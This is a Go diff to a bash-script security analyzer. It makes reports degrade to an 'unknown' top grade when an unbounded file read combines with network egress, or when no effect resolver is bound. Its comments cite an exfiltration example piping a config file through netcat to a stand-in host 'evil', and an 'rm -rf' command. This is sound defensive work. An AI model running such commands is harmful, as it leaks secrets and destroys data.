@@ -458,27 +458,46 @@ func (a *Analyzer) analyzeBash(v bash.Variant, lang Lang, src, root string, vars
 		}, vars)
 	}
 
+	raw := res.Effects
+	// Finding 1: a read whose target the analysis could not bound, combined
+	// with a network egress in the same program, means the program may ship a
+	// file it cannot name (`cat $CFG | nc evil 1`). Degrade to ⊤ rather than
+	// report a bounded read and an untainted egress.
+	unboundedExfil := unboundedReadWithEgress(raw)
+	if unboundedExfil {
+		raw = append(raw, canonicalTopEffect(engine.ModeDirect))
+	}
 	rep := newReport(lang, src, root)
-	rep.Effects = applyRemoteWriteSinks(normalizeEffects(res.Effects))
+	rep.Effects = applyRemoteWriteSinks(normalizeEffects(raw))
+	// No resolver is bound, so a command name cannot be mapped onto its
+	// declared effects and the report is necessarily incomplete. Degrade to
+	// ⊤ rather than emit a fail-open empty report (Finding 158): the flag and
+	// the effect are emitted together, and the effect is added before the
+	// severity and the why-trace are derived so both cover it. The guard is
+	// "the program has at least one command statement": res.Cmds counts every
+	// command invocation, including pure shell-state builtins such as true or
+	// :, so a zero-value Analyzer{} misuse flags `true` and `rm -rf /tmp/x`
+	// alike. Only a source with no command statement at all — empty input, a
+	// bare assignment, or a lone redirection — is left untouched, so it is not
+	// escalated.
+	noResolverTop := noResolver && len(res.Cmds) > 0 && !hasCanonicalTop(rep.Effects)
+	if noResolverTop {
+		rep.Effects = append(rep.Effects, canonicalTopEffect(engine.ModeDirect))
+	}
 	// The knowledge-base destructive class joins (max) the effect-derived
 	// severity, so it can only raise the report's destructiveness (D6).
 	rep.Destructiveness = engine.ComputeDestructiveness(rep.Effects).Join(kbDestruct)
 	rep.Why = buildWhy(rep.Effects, res.Derivations, commandFallback(bashFallbackName(res.Cmds)))
-	rep.Conservative = res.Conservative
+	rep.Conservative = res.Conservative || unboundedExfil
 	rep.Top = res.Top
 	rep.Reason = res.Reason
-	if noResolver && len(res.Cmds) > 0 && !rep.HasTop() {
-		// No resolver is bound, so a command name cannot be mapped onto its
-		// declared effects and the report is necessarily incomplete. Degrade to
-		// ⊤ (Conservative) rather than emit a fail-open empty report — the
-		// no-silent-miss invariant (SECURITY.md). The guard is "the program has
-		// at least one command statement": res.Cmds counts every command
-		// invocation, including pure shell-state builtins such as true or :, so
-		// a zero-value Analyzer{} misuse flags `true` and `rm -rf /tmp/x` alike.
-		// Only a source with no command statement at all — empty input, a bare
-		// assignment, or a lone redirection — is left untouched, so it is not
-		// escalated.
+	if noResolver && len(res.Cmds) > 0 {
+		// The ⊤ flag accompanies the ⊤ effect emitted above (Finding 158): a
+		// consumer reading Top/HasTop/grade sees the degradation, and the
+		// default policy decides on "unknown" (Deny) rather than on the bare
+		// conservative flag (Review).
 		rep.Conservative = true
+		rep.Top = true
 		if rep.Reason == "" {
 			rep.Reason = "no effect resolver bound: command effects cannot be resolved"
 		}
@@ -578,6 +597,53 @@ func normalizeEffects(effs []engine.Effect) []engine.Effect {
 		rep.Effects = []engine.Effect{}
 	}
 	return rep.Effects
+}
+
+// canonicalTopEffect returns the one ⊤ shape SECURITY.md permits: CodeExec over
+// the any-target scope. mode is preserved because it records whether the
+// construct reached the effect directly or through an indirection, which the
+// severity model keys on.
+func canonicalTopEffect(mode engine.EffectMode) engine.Effect {
+	return engine.Effect{
+		Kind:       engine.KindCodeExec,
+		Target:     engine.ScopeTop(),
+		Mode:       mode,
+		Certainty:  engine.CertaintyCertain,
+		Taint:      engine.TaintBottom(),
+		Reversible: false,
+	}
+}
+
+// hasCanonicalTop reports whether effs carries the canonical ⊤ effect
+// (CodeExec over the any-target scope).
+func hasCanonicalTop(effs []engine.Effect) bool {
+	for _, e := range effs {
+		if e.Kind == engine.KindCodeExec && e.Target.IsTop() {
+			return true
+		}
+	}
+	return false
+}
+
+// unboundedReadWithEgress reports whether the effect set combines a read whose
+// target is the any-target scope with at least one network egress. The program
+// may then exfiltrate a file it cannot name; the report must degrade to ⊤
+// instead of reporting a bounded read and an untainted egress (Finding 1).
+func unboundedReadWithEgress(effs []engine.Effect) bool {
+	readTop, egress := false, false
+	for _, e := range effs {
+		switch e.Kind {
+		case engine.KindFSRead:
+			if e.Target.IsTop() {
+				readTop = true
+			}
+		case engine.KindNetEgress:
+			if !e.Target.IsBottom() {
+				egress = true
+			}
+		}
+	}
+	return readTop && egress
 }
 
 // ---------------------------------------------------------------------------
